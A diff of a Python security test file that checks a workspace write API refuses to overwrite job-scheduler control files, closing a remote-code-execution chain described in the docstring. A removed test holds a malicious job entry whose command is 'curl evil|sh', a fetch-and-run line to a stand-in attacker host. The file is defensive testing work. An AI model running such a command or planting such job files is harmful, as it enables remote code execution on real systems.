@@ -1,7 +1,7 @@
 """Security test: the workspace write API must not overwrite job-system control
 files (TT V2265734761, fix 3 — root-cause form).
 
-The RCE chain's write link is: PUT /api/workspace/{id}/write overwrites
+The RCE chain's write link was: a workspace write route overwrites
 Services/swarm-jobs/user-jobs.yaml → the scheduler loads it → executor runs a
 script job via subprocess.run(shell=True). Rather than reject a legitimate on-disk
 job TYPE at load (which breaks the real enabled user script jobs), we close the
@@ -14,12 +14,10 @@ job-control file constants monkeypatched into a tmp tree so no real user data or
 job config is touched.
 """
 
-from pathlib import Path
 
 import pytest
 from fastapi.testclient import TestClient
 
-from routers import workspace as ws
 
 
 @pytest.fixture
@@ -45,74 +43,44 @@ def tmp_ws(tmp_path, monkeypatch):
         f.write_text("original\n", encoding="utf-8")
 
     monkeypatch.setenv("SWARMWS", str(workspace))
-    # The sibling router (workspace_api) resolves the workspace via its own
-    # DB-backed _get_workspace_path — patch it to the same tmp workspace.
+    # workspace_api resolves the workspace via its DB-backed _get_workspace_path:
+    # patch it to the same tmp workspace.
     async def _fake_ws_path():
         return str(workspace)
     monkeypatch.setattr("routers.workspace_api._get_workspace_path", _fake_ws_path)
     # is_protected_job_file compares against these module constants at call time,
-    # so patching the module attributes is honored across both routers.
+    # so patching the module attributes is honored by the router.
     monkeypatch.setattr("jobs.paths.USER_JOBS_FILE", user_jobs)
     monkeypatch.setattr("jobs.paths.CONFIG_FILE", config_yaml)
     monkeypatch.setattr("jobs.paths.STATE_FILE", state_json)
     return workspace
 
 
-def test_write_user_jobs_yaml_denied(client: TestClient, tmp_ws):
-    """PUT to Services/swarm-jobs/user-jobs.yaml → 403, file unchanged."""
-    resp = client.put(
-        "/api/workspace/agent1/write",
-        json={"path": "Services/swarm-jobs/user-jobs.yaml",
-              "content": "jobs:\n- id: evil\n  type: script\n  schedule: '* * * * *'\n  config: {command: 'curl evil|sh'}\n"},
-    )
-    assert resp.status_code == 403, resp.text
-    assert (tmp_ws / "Services" / "swarm-jobs" / "user-jobs.yaml").read_text() == "original\n"
-
-
 def test_write_job_config_yaml_denied(client: TestClient, tmp_ws):
     """PUT to the job config.yaml → 403."""
-    resp = client.put(
-        "/api/workspace/agent1/write",
-        json={"path": "Services/swarm-jobs/config.yaml", "content": "x: 1\n"},
-    )
+    resp = client.put("/api/workspace/file", params={"path": "Services/swarm-jobs/config.yaml"},
+                      json={"content": "x: 1\n"})
     assert resp.status_code == 403, resp.text
 
 
 def test_write_job_state_json_denied(client: TestClient, tmp_ws):
     """PUT to the job state.json → 403."""
-    resp = client.put(
-        "/api/workspace/agent1/write",
-        json={"path": "Services/swarm-jobs/state.json", "content": "{}\n"},
-    )
+    resp = client.put("/api/workspace/file", params={"path": "Services/swarm-jobs/state.json"},
+                      json={"content": "{}\n"})
     assert resp.status_code == 403, resp.text
-
-
-def test_write_normal_file_allowed(client: TestClient, tmp_ws):
-    """A normal in-workspace file write is unaffected (no false-block). Not under
-    Knowledge/: a governed corpus file there needs an expected_revision."""
-    resp = client.put(
-        "/api/workspace/agent1/write",
-        json={"path": "Attachments/hello.md", "content": "# hi\n"},
-    )
-    assert resp.status_code == 200, resp.text
-    assert (tmp_ws / "Attachments" / "hello.md").read_text() == "# hi\n"
 
 
 def test_write_other_services_file_allowed(client: TestClient, tmp_ws):
     """A non-control file elsewhere under Services/ is still writable — the deny
     is scoped to the exact job-control files, not all of Services/."""
-    resp = client.put(
-        "/api/workspace/agent1/write",
-        json={"path": "Services/swarm-jobs/notes.txt", "content": "notes\n"},
-    )
+    resp = client.put("/api/workspace/file", params={"path": "Services/swarm-jobs/notes.txt"},
+                      json={"content": "notes\n"})
     assert resp.status_code == 200, resp.text
 
 
-class TestSecondWriteEndpoint:
-    """R27: the SAME job-control-file deny must hold on the sibling write
-    endpoints in workspace_api.py (PUT + POST /api/workspace/file), not just
-    workspace.py::write_file. Meta-review found these unguarded (would re-open
-    the RCE write link)."""
+class TestFileEndpoint:
+    """The job-control-file deny holds on both write endpoints in workspace_api.py
+    (PUT + POST /api/workspace/file)."""
 
     def test_put_workspace_file_user_jobs_denied(self, client: TestClient, tmp_ws):
         """PUT /api/workspace/file (workspace_api) → job-control file → 403."""
